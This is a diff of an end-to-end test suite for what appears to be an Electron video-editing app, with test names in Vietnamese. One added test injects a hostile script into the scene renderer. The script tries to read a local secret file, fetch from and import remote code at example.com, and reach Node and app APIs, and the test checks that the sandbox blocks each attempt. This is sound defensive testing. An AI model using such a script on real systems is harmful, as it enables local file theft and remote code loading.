@@ -716,7 +716,7 @@ const tests = [
     try {
       const init = await rpc('initialize', { protocolVersion: '2025-06-18', capabilities: {}, clientInfo: { name: 't', version: '1' } });
       assert.strictEqual(init.result.protocolVersion, '2025-06-18');
-      assert.strictEqual((await rpc('tools/list')).result.tools.length, 7);
+      assert.strictEqual((await rpc('tools/list')).result.tools.length, 9);
       await sleep(600);
       assert(JSON.parse((await call('capcap_state', {})).content[0].text).clips.length === 1);
       const edit = await call('capcap_edit', { actions: [{ type: 'add_text', text: 'Chào từ Claude', start: 1, duration: 2 }] });
@@ -1387,11 +1387,12 @@ const tests = [
     assert(ids.length >= 14, String(ids.length));
     for (const id of ids) {
       await js(`document.querySelector('[data-ext="${id}"]').click();0`);
-      const r = await js(`({ mota: document.querySelector('.ext-desc').textContent.length, nut: document.querySelectorAll('[data-go], [data-get], [data-act]').length, link: document.querySelector('[data-repo]').title })`);
+      const r = await js(`({ mota: document.querySelector('.ext-desc').textContent.length, nut: document.querySelectorAll('[data-go], [data-get], [data-act]').length, link: (document.querySelector('[data-repo]') || {}).title })`);
+      if (['film', 'xuong'].includes(id)) r.link = 'https://github.com/iamwuyt/capcap-studio'; // hai mục do CapCap viết
       assert(r.mota > 60 && r.nut > 0 && /^https:\/\/github\.com\/[\w.-]+\/[\w.-]+$/.test(r.link), `${id}: ${JSON.stringify(r)}`);
       await js(`document.querySelector('[data-back]').click();0`);
     }
-    await js(`(()=>{const q=document.querySelector('[data-ext-q]');q.value='chu thich';q.dispatchEvent(new Event('input'))})();0`);
+    await js(`(()=>{const q=document.querySelector('[data-ext-q]');q.value='lam net bang card';q.dispatchEvent(new Event('input'))})();0`);
     await until(() => js(`document.querySelectorAll('[data-ext]').length === 1`), 'tìm không dấu');
     await js(`(()=>{const q=document.querySelector('[data-ext-q]');q.value='';q.dispatchEvent(new Event('input'))})();0`);
     await sleep(300);
@@ -1441,6 +1442,99 @@ const tests = [
     const out = await js(`CapCapTools.context().exportVariant({ name: 'gl_thu' }, () => false)`);
     assert(fs.existsSync(out) && fs.statSync(out).size > 5000);
     await until(() => !fs.readdirSync(path.join(userData, 'tool-tmp')).some((f) => f.startsWith('ct_')), 'dọn tệp tạm sau khi xuất', 4000);
+  }],
+  ['Cài đặt: ô key nào cũng có nút Hiện, đóng hộp thì key được che lại', async () => {
+    const ids = await js(`(() => { document.getElementById('aiModal').classList.add('open'); return [...document.querySelectorAll('#aiModal input[type="password"]')].map((x) => x.id); })()`);
+    assert.deepStrictEqual(ids, ['geminiKeyInput', 'groqKeyInput', 'claudeKeyInput', 'pixabayKeyInput', 'freesoundKeyInput', 'khoTokenInput']);
+    const look = () => js(`[...document.querySelectorAll('[data-show-key]')].map((b) => document.getElementById(b.dataset.showKey).type + ':' + b.textContent)`);
+    await js(`document.querySelectorAll('[data-show-key]').forEach((b) => b.click());0`);
+    assert.deepStrictEqual(await look(), ids.map(() => 'text:Ẩn'));
+    await js(`document.querySelector('[data-show-key="khoTokenInput"]').click();0`);
+    assert.strictEqual(await js(`document.getElementById('khoTokenInput').type`), 'password');
+    await js(`document.getElementById('aiModal').classList.remove('open');0`);
+    await sleep(80);
+    assert.deepStrictEqual(await look(), ids.map(() => 'password:Hiện'));
+  }],
+  ['Xưởng cảnh: Agent vẽ cảnh, sửa lại, hoàn tác, mở lại dự án vẫn sửa được mã nguồn', async () => {
+    const p = makeProject('CANH', [video], media);
+    await openProject(p);
+    const r = await cmd([{ type: 'create_scene', template: 'so-lon', values: { so: '42 km', nhan: 'Quãng đường' }, secs: 1, start: 0, as: 'a' }]);
+    assert(r.results[0].ok, JSON.stringify(r.results[0]).slice(0, 300));
+    const one = async () => (await state()).clips.find((c) => c.id !== 'v1');
+    const first = await one();
+    const srcOf = () => js(`(() => { const C = CapCapTools.context(); const c = C.state.clips.find((x) => x.id === '${first.id}'); const m = C.state.mediaLibrary.find((x) => x.id === c.mediaId); return JSON.stringify({ file: c.filePath, v: m.canh && m.canh.v, html: Boolean(m.canh && m.canh.html), made: m.made }); })()`).then(JSON.parse);
+    const a = await srcOf();
+    assert(fs.existsSync(a.file) && a.html && a.v.so === '42 km' && a.made === 'xuong-canh');
+    const up = await cmd([{ type: 'update_scene', clipId: first.id, values: { so: '50 km' } }]);
+    assert(up.results[0].ok, JSON.stringify(up.results[0]).slice(0, 300));
+    const b = await srcOf();
+    assert(b.file !== a.file && b.v.so === '50 km' && b.v.nhan === 'Quãng đường', 'Sửa một ô không được mất ô khác');
+    await click('btnUndo');
+    assert.strictEqual((await srcOf()).file, a.file);
+    await click('btnRedo');
+    await menu('save-project');
+    await openProject(makeProject('CANH2', [], []));
+    await openProject(p);
+    assert.strictEqual((await srcOf()).v.so, '50 km');
+    for (const bad of [{ type: 'create_scene', template: 'khong-co', values: {} }, { type: 'create_scene', html: '   ' }, { type: 'update_scene', clipId: 'v1', values: { so: '1' } }, { type: 'update_scene', clipId: 'ma-la' }]) {
+      const x = await cmd([bad]);
+      assert(x.results[0].ok === false && !/undefined|\[object|is not/.test(x.results[0].msg), JSON.stringify(x.results[0]).slice(0, 200));
+    }
+  }],
+  ['Xưởng cảnh: mã độc không ra khỏi khung, mã treo tự thoát, cảnh sau vẫn chạy', async () => {
+    const secret = path.join(TMP, 'bi-mat.txt');
+    fs.writeFileSync(secret, 'MAT');
+    const look = (html, more = {}) => js(`window.capcapAPI.scene.look(${JSON.stringify({ html, w: 360, h: 640, secs: 1, times: [0.5], ...more })}).then((r) => JSON.stringify({ ...r, shots: (r.shots || []).length }))`).then(JSON.parse);
+    const spy = await look(`<p id="o">a</p><script>
+      const say = []; const add = (k, v) => { say.push(k + '=' + v); };
+      window.hop = Promise.allSettled([
+        fetch('file:///${secret.replace(/\\/g, '/')}').then(() => add('tep', 1)),
+        fetch('https://example.com/').then(() => add('mang', 1)),
+        import('https://example.com/a.js').then(() => add('ma', 1))
+      ]).then(() => { if (typeof require !== 'undefined' || typeof process !== 'undefined' || window.capcapAPI) add('app', 1); try { window.open('https://example.com'); location.href = 'https://example.com'; } catch (e) {} if (say.length) throw new Error('RO RI ' + say.join()); });
+      gsap.to('#o', { x: 100, duration: 1 });</script>`);
+    assert(!/RO RI/.test(JSON.stringify(spy)), JSON.stringify(spy).slice(0, 300));
+    const broken = await look('<p>a</p><script>khong.co.gi()</script>');
+    assert(broken.ok && broken.errors.length > 0, 'Mã lỗi phải được báo để AI sửa');
+    const hang = await look('<p>a</p><script>for (;;) {}</script>');
+    assert(hang.ok === false && /quá lâu|vô tận/.test(hang.error), JSON.stringify(hang).slice(0, 200));
+    const good = await look('<p id="k" style="color:#fff;font-size:40px">Chào</p><script>gsap.from("#k",{opacity:0,duration:.4})</script>');
+    assert(good.ok && good.shots === 1 && good.errors.length === 0, `Cảnh sau phải chạy lại được: ${JSON.stringify(good).slice(0, 200)}`);
+  }],
+  ['Dựng cả video từ danh sách cảnh: một lần hoàn tác, cảnh sai vẫn ra bản dựng, công cụ báo lỗi dễ hiểu', async () => {
+    await openProject(makeProject('PHIM', [text('cu', 'CU')], media));
+    const r = await cmd([{ type: 'make_video', style: 'neon', music: 'khong', voice: 'khong', scenes: [
+      { kind: 'canh', tpl: 'mo-dau', v: { chinh: 'Vì sao trời xanh?' }, secs: 1.2 },
+      { kind: 'clip', media: 'red.mp4', secs: 1.2 },
+      { kind: 'canh', tpl: 'mau-khong-co', v: { chinh: 'Vẫn phải ra cảnh' }, secs: 1.2 }
+    ] }]);
+    assert(r.results[0].ok, JSON.stringify(r.results[0]).slice(0, 300));
+    const clips = (await state()).clips;
+    const line = clips.filter((c) => c.track === 'V1').sort((x, y) => x.start - y.start);
+    assert(line.length >= 2, `V1: ${JSON.stringify(line.map((c) => c.name))}`);
+    line.forEach((c, i) => { if (i) assert(Math.abs(c.start - line[i - 1].start - line[i - 1].duration) < 0.06, 'Cảnh phải nối liền'); });
+    await click('btnUndo');
+    assert.deepStrictEqual((await state()).clips.map((c) => c.id), ['cu'], 'Một lần hoàn tác là về như cũ');
+    const list = await cmd([{ type: 'list_extras', kind: 'tool' }, { type: 'list_extras', kind: 'form' }, { type: 'list_extras', kind: 'la' }]);
+    assert(list.results[0].items.length > 10 && list.results[1].items.length > 10 && list.results[2].ok === false, JSON.stringify(list.results).slice(0, 300));
+    for (const bad of [{ type: 'run_tool', tool: 'khong-co' }, { type: 'run_tool', tool: 'xoa-vat' }, { type: 'make_video', scenes: [] }]) {
+      const x = await cmd([bad]);
+      assert(x.results[0].ok === false && !/undefined|\[object|is not a/.test(x.results[0].msg), JSON.stringify(x.results[0]).slice(0, 200));
+    }
+  }],
+  ['Màu bản xuất trùng khung xem trước: ảnh, bộ lọc gốc, dải đen', async () => {
+    const { spawnSync } = require('child_process');
+    const ff = require(path.join(APP, 'electron', 'ffmpeg-engine.js')).resolveBinary('ffmpeg');
+    const still = { id: 'i1', mediaId: 'mi', type: 'image', track: 'V1', name: 'blue.png', filePath: file('blue.png'), start: 0, duration: 1, scale: 400, volume: 100, effect: 'none', filterPreset: 'none' };
+    for (const [n, look] of [['goc', {}], ['vintage', { filterPreset: 'vintage' }], ['dai', { effect: 'cinema_bars' }]]) {
+      await openProject(makeProject(`MAU_${n}`, [{ ...still, ...look }], media));
+      await js(`CapCapTools.context().seek(0.5);0`);
+      await sleep(700);
+      const seen = JSON.parse(await js(`(() => { const c = document.getElementById('previewCanvas'); const g = c.getContext('2d'); return JSON.stringify([[0.5, 0.5], [0.5, 0.03]].map(([x, y]) => [...g.getImageData(Math.floor(c.width * x), Math.floor(c.height * y), 1, 1).data].slice(0, 3))); })()`));
+      const out = await js(`CapCapTools.context().exportVariant({ name: 'mau_${n}' }, () => false)`);
+      const px = spawnSync(ff, ['-v', 'error', '-ss', '0.5', '-i', out, '-frames:v', '1', '-vf', 'scale=100:100:in_color_matrix=bt709:in_range=tv:out_range=pc,format=rgb24', '-f', 'rawvideo', '-']).stdout;
+      [[50, 50], [50, 3]].forEach(([x, y], i) => { const k = (y * 100 + x) * 3; for (let c = 0; c < 3; c++) assert(Math.abs(px[k + c] - seen[i][c]) <= 10, `${n} điểm ${i}: xuất ${[...px.subarray(k, k + 3)]} xem ${seen[i]}`); });
+    }
   }],
   ['Không có lỗi DOM hay lỗi script', async () => {
     assert.deepStrictEqual(domErrors, []);
